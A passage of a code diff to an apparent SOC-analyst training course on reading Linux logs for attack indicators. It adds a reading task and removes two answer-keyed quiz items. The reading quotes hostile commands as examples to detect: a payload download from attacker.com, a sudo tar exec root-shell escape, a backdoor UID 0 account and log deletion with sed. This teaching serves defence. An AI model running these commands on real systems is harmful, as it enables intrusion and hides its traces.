where? Any sudo activity?\n3. **Check processes**: \`ps aux\`: any unexpected processes running from /tmp or with suspicious names?\n4. **Check network connections**: \`ss -tulpn\` / \`netstat -tulpn\`: any unexpected listening ports or outbound connections?\n5. **Check persistence**: crontabs, /etc/cron.d, systemd services, authorized_keys\n6. **Check auditd**: What commands were run? Any file modifications to sensitive files?\n7. **Preserve evidence**: If this is a serious incident, take a memory dump and disk image before any remediation. Evidence preservation comes before cleanup.\n8. **Remediate**: Block attacker access (change passwords, remove SSH keys, remove cron jobs), patch the exploited vulnerability, monitor for re-entry.`,
+      content: `As a SOC analyst, you will develop an eye for anomalies: log entries that stand out because they are unusual, suspicious, or simply wrong. Here is a compilation of the most important attack indicators to look for across Linux log files.\n\n**Authentication Indicators**\n\n- **Multiple 'Failed password for root'** from the same external IP: Automated brute force against the root account. Common and usually noise, but track if intensity increases or switches to valid usernames.\n- **'Accepted password for root'** from any external IP: Very suspicious. Root SSH login should be disabled (\`PermitRootLogin no\`). If you see a successful root login from an external IP, treat it as a critical incident immediately.\n- **'Failed password for invalid user X'**: The username X does not exist. Attacker is guessing usernames. Compile a list of attempted usernames. They may reveal attacker knowledge about your organization's naming convention.\n- **Sudden stop in SSH failures followed by successful login**: Brute force succeeded. Investigate the session.\n- **SSH login from a new country for a known user**: Possible credential theft. Cross-reference with business travel records.\n\n**Privilege Escalation Indicators**\n\n- **sudo: user NOT in sudoers file**: \`sudo: alice : user NOT in sudoers ; TTY=pts/0 ; PWD=/home/alice ; USER=root ; COMMAND=/bin/bash\` (the user's terminal shows 'alice is not in the sudoers file'). A user tried to run sudo but is not authorized. Could be an attacker trying privilege escalation with a compromised low-priv account.\n- **sudo command = 'bash', 'sh', 'su'**: \`sudo bash\` or \`sudo su -\` spawns an unrestricted root shell. Legitimate admins occasionally do this, but it should be rare and expected.\n- **A narrow sudo rule used as a shell**: a rule such as \`NOPASSWD: /usr/bin/tar\` looks harmless, but many programs can start another program. \`sudo tar ... --checkpoint-action=exec=/bin/bash\` (and similar options in find, vim, less or awk) turns a backup right into a root shell. A sudo COMMAND line with exec, shell or -c arguments on an allowed program is a root shell in disguise.\n- **sudo lines in the journal but not in auth.log**: on Debian and Ubuntu, rsyslog copies sudo and sshd messages from the journal into auth.log. If \`journalctl _COMM=sudo\` shows lines for minutes where auth.log shows none, and auth.log was modified after the session ended, someone edited the file.\n- **Modification of /etc/sudoers or /etc/sudoers.d/**: auditd key 'sudoers_change'. Any modification is extremely sensitive.\n- **New user added with UID 0**: \`useradd -u 0 -o backdoor\` creates a second root account. Look for new entries in /etc/passwd with UID 0.\n\n**Persistence Indicators**\n\n- **New cron entries appearing in /var/spool/cron/ or /etc/cron.d/**: auditd key 'cron_change'. Legitimate cron additions are usually documented changes. Unexpected ones are red flags.\n- **wget or curl commands downloading to /tmp**: \`wget http://attacker.com/payload -O /tmp/.x\`: downloading a payload. Check web server logs if the download source is internal.\n- **chmod +x or chmod 4755 on files in /tmp**: Making downloaded files executable, or adding SUID.\n- **New entries in ~/.ssh/authorized_keys**: SSH backdoor. auditd 'ssh_key_change' key.\n- **New service enabled**: \`systemctl enable malicious.service\`\n\n**Lateral Movement and Exfiltration Indicators**\n\n- **SSH outbound from a server** (not a workstation): Servers should not be initiating SSH connections to external IPs. This is a common sign of a compromised server being used as a pivot point.\n- **curl/wget to external IPs from a server** that normally only serves web traffic: Possible data exfiltration or C2 beacon.\n- **Large data transfers detected in web server access.log**: POST requests with large body sizes to unusual endpoints could be exfiltration via the web application.\n- **New listening ports**: \`netstat -tulpn\` or \`ss -tulpn\` shows a new port listening that was not there before: possible backdoor shell.\n\n**Log Tampering Indicators**\n\n- **Timestamps jump or gap**: If auth.log shows 10:00 then jumps to 14:00 with no entries, someone may have deleted log lines with \`sed -i '/root/d' /var/log/auth.log\`.\n- **Log file modification time is newer than last entries**: The file was written after the last log entry: possible log editing.\n- **auditd reports file open for write on /var/log/auth.log**: An attacker editing the log file.\n- **journald logs show gaps**: Systemd journal has sequence numbers. Gaps indicate tampering.\n\n**Investigation Workflow for Linux Incidents**\n\n1. **Confirm the scope**: Which machine? What time did suspicious activity start? Is this one machine or many?\n2. **Check authentication first**: auth.log, who logged in, when, from where? Any sudo activity?\n3. **Check processes**: \`ps aux\`: any unexpected processes running from /tmp or with suspicious names?\n4. **Check network connections**: \`ss -tulpn\` / \`netstat -tulpn\`: any unexpected listening ports or outbound connections?\n5. **Check persistence**: crontabs, /etc/cron.d, systemd services, authorized_keys\n6. **Check auditd**: What commands were run? Any file modifications to sensitive files?\n7. **Preserve evidence**: If this is a serious incident, take a memory dump and disk image before any remediation. Evidence preservation comes before cleanup.\n8. **Remediate**: Block attacker access (change passwords, remove SSH keys, remove cron jobs), patch the exploited vulnerability, monitor for re-entry.`,
     } satisfies ReadingTask,
 
-    // -------------------------------------------------------------------------
-    // Question 3
-    // -------------------------------------------------------------------------
-    {
-      type: "question",
-      id: "linux-logs-q3",
-      question:
-        "An auditd event shows 'auid=1001' and 'euid=0'. The /etc/passwd file shows 'alice:x:1001:1001:Alice:/home/alice:/bin/bash'. What does this auditd record tell you?",
-      options: [
-        "auid=1001 marks an anonymous network session, since IDs above 1000 are unauthenticated in auditd",
-        "Alice (UID 1001) is the original login, since auid persists through su/sudo; euid=0 means the command ran as root",
-        "euid=0 shows Alice's own account has UID 0 in /etc/passwd, so she is a permanent superuser",
-        "euid=0 is the auditd code for a denied privilege escalation, so the command never executed",
-      ],
-      answer: 1,
-      explanation:
-        "In auditd, 'auid' (Audit User ID) is set when a user logs in and remains constant throughout their session, even after sudo or su. This is specifically designed for accountability: you can always trace an action back to the original login. 'euid' (Effective User ID) changes when privileges are elevated. euid=0 = running as root. So auid=1001 + euid=0 means: Alice logged in (auid=1001) and then escalated to root (euid=0) via sudo or su to run this command. This is critical for post-incident attribution, even if an attacker compromises a service account and escalates, auid still tracks who originally authenticated.",
-      xp: 30,
-    } satisfies QuestionTask,
+    // Rule 1 production task: prove the brute force succeeded, trace root, spot the edited auth.log, contain (replaces q1, q3, q4 and flag1).
+    LINUX_LOGS_GOT_IN,
 
-    // -------------------------------------------------------------------------
-    // Question 4
-    // -------------------------------------------------------------------------
-    {
-      type: "question",
-      id: "linux-logs-q4",
-      question:
-        "While reviewing a compromised server's /var/log/auth.log, you notice the file has a 12-hour gap: entries go from 14:32 to 02:47 with nothing in between, then resume, and the last entry in the file is 03:10. The file modification time (from 'ls -la') is 05:26. What does this suggest?",
-      options: [
-        "The server was shut down overnight for power saving and resumed at 02:47, so no further action is needed",
-        "An attacker likely edited auth.log to delete 12 hours of activity; check SIEM forwarding for the missing period",
-        "rsyslogd crashed and restarted at 02:47, a known Debian bug that leaves a 12-hour gap without a restart message",
-        "logrotate ran at 02:47 and moved the missing entries into auth.log.1, so the gap is expected",
-      ],
-      answer: 1,
-      explanation:
-        "A 12-hour gap in auth.log is a major red flag, and a modification time of 05:26 is newer than the 03:10 last entry, so the file was written after its last log line: the reading's sign of possible log editing. Legitimate causes (server offline, syslog crash, log rotation) are possible but should be verifiable: check if the server has uptime records covering that period ('uptime' command or /proc/uptime), check if the syslog daemon shows restart events in /var/log/syslog, and check if auth.log.1 or auth.log.gz (rotated backup) covers the missing period. If none of these explain the gap, log tampering is likely. This is why SOC teams use SIEM log forwarding, if logs were forwarded to the SIEM before the attacker deleted them, you may still be able to recover the missing period from the SIEM's index.",
-      xp: 35,
-    } satisfies QuestionTask,
+
   ],
 };
 
